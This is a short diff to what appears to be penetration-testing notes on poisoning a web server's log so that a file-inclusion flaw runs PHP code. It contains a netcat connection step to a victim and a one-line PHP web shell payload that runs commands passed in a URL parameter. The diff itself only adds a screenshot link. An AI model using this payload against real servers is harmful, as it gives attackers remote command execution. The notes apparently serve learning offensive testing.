@@ -14,3 +14,4 @@ To display content
 Make log file to contain PHP code
 * In attacker IP, `nc -nv victim_ip 80`
 * Key in and press ENTER several times: `<?php echo shell_exec($_GET['cmd']);?>`
+![image](https://user-images.githubusercontent.com/55306768/70605757-aecd0800-1c2d-11ea-88de-0f655f7ea67d.png)
